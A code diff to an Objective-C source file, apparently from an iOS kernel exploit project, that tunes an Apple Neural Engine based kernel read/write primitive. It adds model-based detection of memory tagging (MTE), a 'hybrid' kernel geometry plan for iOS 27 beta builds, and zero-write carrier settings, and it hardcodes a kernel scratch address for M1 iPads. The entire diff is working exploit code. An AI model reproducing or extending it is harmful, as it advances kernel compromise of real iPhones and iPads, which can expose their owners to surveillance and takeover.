@@ -3,6 +3,7 @@
 
 #import <dlfcn.h>
 #import <objc/message.h>
+#import <stdlib.h>
 #import <string.h>
 #import <sys/sysctl.h>
 
@@ -82,6 +83,27 @@ static BOOL KRWIsIPadAir5M1(void) {
     return (strcmp(machine, "iPad13,16") == 0 ||
             strcmp(machine, "iPad13,17") == 0) &&
         strcmp(KRWOffsetsBuild(machine, build), "24A446") == 0;
+}
+
+/* Matches device_has_mte() in Cyanide/kexploit/offsets.m. Kept local via
+ * sysctlbyname so target.m stays self-contained and sysctl-mockable in host
+ * tests. M1 iPads and other non-MTE 42-bit kernels must not set kernelUsesMTE:
+ * bits 59:56 are PAC/sign bits on them, and re-merging them into a canonical
+ * 0xfffffe... pointer builds a non-canonical 0xfXfffe... address that faults
+ * socket preflight (Revealer-team/Terminus PR #65, verified on iPad13,4). */
+static BOOL KRWTargetHardwareMTE(void) {
+    char machine[64] = {0};
+    size_t sz = sizeof(machine);
+    if (sysctlbyname("hw.machine", machine, &sz, NULL, 0) != 0) return NO;
+    if (strncmp(machine, "iPhone", 6) == 0) return atoi(machine + 6) >= 18;
+    if (strncmp(machine, "iPad", 4) == 0) {
+        if (atoi(machine + 4) >= 17) return YES;
+        return strcmp(machine, "iPad14,3") == 0 ||
+               strcmp(machine, "iPad14,4") == 0 ||
+               strcmp(machine, "iPad14,5") == 0 ||
+               strcmp(machine, "iPad14,6") == 0;
+    }
+    return NO;
 }
 
 static void KRWUseTemplates(KRWTarget *target,
@@ -185,8 +207,17 @@ BOOL KRWTargetConfigure(const KRWKernelLayout *layout,
         layout->readPostObjectLinkOffset != 0 &&
         layout->readSinkLowPlane == 237 &&
         layout->writeLowPlane == 93;
+    // Hybrid geometry pairs the legacy read sink planes with the redirect
+    // write planes and link (seen on 27.0 beta kernels, e.g. 24A5370h).
+    // Scoped to subtype 10/11 whose generic one-map zero plan was verified
+    // on iPhone18,3 / 24A5370h (Revealer-team/Terminus PR #63).
+    const BOOL hybridGeometry =
+        layout->readPostObjectLinkOffset != 0 &&
+        layout->readSinkLowPlane == 235 &&
+        layout->writeLowPlane == 93 &&
+        (hwxCPUSubtype == 10 || hwxCPUSubtype == 11);
     const BOOL m1IPad = KRWIsIPadAir5M1();
-    if (!legacyGeometry && !redirectGeometry) {
+    if (!legacyGeometry && !redirectGeometry && !hybridGeometry) {
         return KRWTargetFail(errorMessage,
             @"the derived ANE carrier geometry has no supported model plan");
     }
@@ -282,6 +313,17 @@ BOOL KRWTargetConfigure(const KRWKernelLayout *layout,
             break;
         case 10:
         case 11:
+            if (hybridGeometry) {
+                // The two-map zero_h18 carrier is rejected at program load
+                // (ANE code 6) with hybrid geometry, so use the generic
+                // one-map zero carrier and accept a completed load as well
+                // as the post-store reject (Terminus PR #63).
+                configured.transientZeroWrite = YES;
+                configured.zeroMapCount = 1;
+                configured.acceptsCompletedLoad = YES;
+                zero = &kZeroGeneric;
+                break;
+            }
             configured.transientZeroWrite = redirectGeometry;
             configured.zeroMapCount = redirectGeometry ? 2 : 1;
             zero = redirectGeometry ? &kZeroRedirect : &kZeroGeneric;
@@ -294,7 +336,8 @@ BOOL KRWTargetConfigure(const KRWKernelLayout *layout,
             [NSString stringWithFormat:
                 @"ANE subtype %u has no confirmed plan for %@ geometry",
                 hwxCPUSubtype,
-                redirectGeometry ? @"redirect" : @"legacy"]);
+                redirectGeometry ? @"redirect" :
+                hybridGeometry ? @"hybrid" : @"legacy"]);
     }
     // Legacy subtype 5 keeps the two-map zero carrier but saves the exact
     // caller procedure at plane 165. Other two-map callers use plane 163.
@@ -341,7 +384,7 @@ BOOL KRWTargetConfigure(const KRWKernelLayout *layout,
     configured.bulkReadAckDataBase = layout->bulkReadAckDataBase;
     configured.bulkReadAckFlavor = 5;
     configured.bulkReadAckCount = 12;
-    configured.kernelUsesMTE = !m1IPad;
+    configured.kernelUsesMTE = KRWTargetHardwareMTE();
     if (m1IPad) {
         // Loader-zeroed M1 scratch window used by the two-map H18 zero graph.
         configured.scratchBase = 0xfffffe000b6e3b40ULL;
